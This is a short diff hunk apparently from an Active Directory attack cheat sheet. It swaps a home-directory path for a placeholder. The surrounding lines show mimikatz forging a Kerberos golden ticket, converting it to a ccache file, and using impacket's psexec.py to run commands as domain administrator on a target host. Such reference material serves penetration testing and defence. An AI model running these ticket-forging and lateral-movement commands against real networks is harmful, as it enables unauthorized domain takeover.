@@ -158,7 +158,7 @@ mimikatz $ kerberos::golden /domain:jurassic.park /sid:S-1-5-21-1339291983-13491
 # Then use the same steps as a Golden ticket
 mimikatz $ misc::convert ccache ticket.kirbi
 
-root@kali:/tmp$ export KRB5CCNAME=/home/user/ticket.ccache
+root@kali:/tmp$ export KRB5CCNAME=<WORKDIR>/ticket.ccache
 root@kali:/tmp$ ./psexec.py -k -no-pass -dc-ip 192.168.1.1 AD/administrator@192.168.1.100 
 ```
 
